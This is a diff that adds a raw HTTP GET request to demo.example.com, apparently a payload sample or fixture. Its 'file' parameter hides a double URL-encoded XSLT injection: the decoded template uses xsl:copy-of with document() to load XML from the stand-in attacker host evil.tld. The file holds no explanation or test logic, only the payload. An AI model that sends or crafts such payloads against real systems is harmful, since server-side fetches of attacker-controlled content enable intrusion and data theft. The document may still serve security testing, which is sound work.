@@ -1,0 +1,4 @@
+GET /a?file=%253Cxsl%253Atemplate%2Bmatch%253D%2522%252F%2522%253E%253Cxsl%253Acopy-of%2Bselect%253D%2522document%2528%2527http%253A%252F%252Fevil.tld%252Fx.xml%2527%2529%2522%252F%253E%253C%252Fxsl%253Atemplate%253E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
